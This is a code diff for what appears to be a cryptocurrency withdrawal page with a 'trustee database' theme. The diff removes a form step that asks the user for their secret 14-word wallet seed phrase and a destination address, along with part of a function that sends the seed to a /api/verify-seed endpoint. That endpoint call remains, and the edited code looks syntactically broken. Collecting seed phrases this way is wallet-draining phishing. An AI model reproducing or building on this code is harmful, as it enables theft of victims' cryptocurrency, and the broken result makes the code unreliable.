@@ -395,25 +395,8 @@
                     Available Transferrable Balance: <strong id="modal-transfer-balance" class="text-sm font-bold text-emerald-900">$0.00</strong>
                 </div>
             </div>
-
-            <!-- STEP 2: Seed Phrase & Destination (Initially Hidden until Step 1 is verified) -->
-            <div id="step-2-container" class="space-y-3 opacity-40 pointer-events-none transition-opacity">
-                <span class="text-xs font-mono font-bold text-textMain block uppercase tracking-wider">Step 2: Seed Phrase & Destination</span>
-                
-                <div class="space-y-1">
-                    <label class="text-[10px] font-mono text-textMuted block">14-Word Seed Phrase Authorization</label>
-                    <textarea id="seed-input" rows="2" placeholder="Enter your secret 14-word seed phrase..." class="w-full min-w-0 text-xs font-mono p-2.5 border border-borderSubtle rounded-lg bg-slate-50 focus:outline-none focus:ring-2 focus:ring-slate-900"></textarea>
-                </div>
-
-                <div class="space-y-1">
-                    <label class="text-[10px] font-mono text-textMuted block">Destination Wallet Address</label>
-                    <input type="text" id="dest-address" placeholder="0x... or btc1..." class="w-full min-w-0 text-xs font-mono p-2.5 border border-borderSubtle rounded-lg bg-slate-50 focus:outline-none focus:ring-2 focus:ring-slate-900">
-                </div>
-            </div>
-
-            <div class="flex gap-3 pt-2">
+<div class="flex gap-3 pt-2">
                 <button onclick="closeWithdrawModal()" class="flex-1 bg-slate-100 hover:bg-slate-200 text-textMain font-mono text-xs py-3 rounded-lg transition-all cursor-pointer">Cancel</button>
-                <button onclick="authorizeFinalTransfer()" id="authorize-btn" disabled class="flex-1 bg-slate-300 text-slate-500 font-mono text-xs py-3 rounded-lg shadow-sm transition-all cursor-not-allowed">Authorize Final Transfer</button>
             </div>
         </div>
     </div>
@@ -659,15 +642,6 @@
                 showNotification("Error connecting to trustee database server.");
             });
         }
-
-        function authorizeFinalTransfer() {
-            const seedInput = document.getElementById('seed-input').value.trim();
-            const destAddress = document.getElementById('dest-address').value.trim();
-
-            if (!seedInput || !destAddress) {
-                showNotification("Please enter your 14-word seed phrase and destination address.");
-                return;
-            }
 
             fetch('/api/verify-seed', {
                 method: 'POST',
